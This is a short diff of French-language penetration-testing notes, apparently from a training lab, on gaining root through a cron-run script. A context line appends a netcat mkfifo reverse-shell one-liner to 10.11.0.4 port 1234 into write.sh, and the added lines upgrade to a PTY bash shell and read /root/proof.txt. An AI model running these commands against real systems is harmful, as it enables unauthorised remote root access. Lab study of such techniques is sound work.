@@ -37,6 +37,11 @@ Excécution d'un cron tab avec root
 Write.sh
 echo "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.11.0.4 1234 >/tmp/f" >> write.sh
 
+obtenir un shell
+ python3 -c "import pty; pty.spawn('/bin/bash')"
+cat /root/proof.txt
+
+
 
 
 
